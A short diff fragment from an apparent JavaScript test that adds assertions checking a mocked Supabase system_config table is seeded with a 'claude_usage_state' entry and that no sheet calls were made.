+  const seededUsageCfg = h.supabase.__getRows("system_config").find((r) => r.key === "claude_usage_state");
+  assert.ok(seededUsageCfg?.value?.config, "systemConfig.js must seed claude_usage_state in Supabase without calling AC sheet");
+  assert.equal(h.rawSheets.__calls.length, 0);
 });
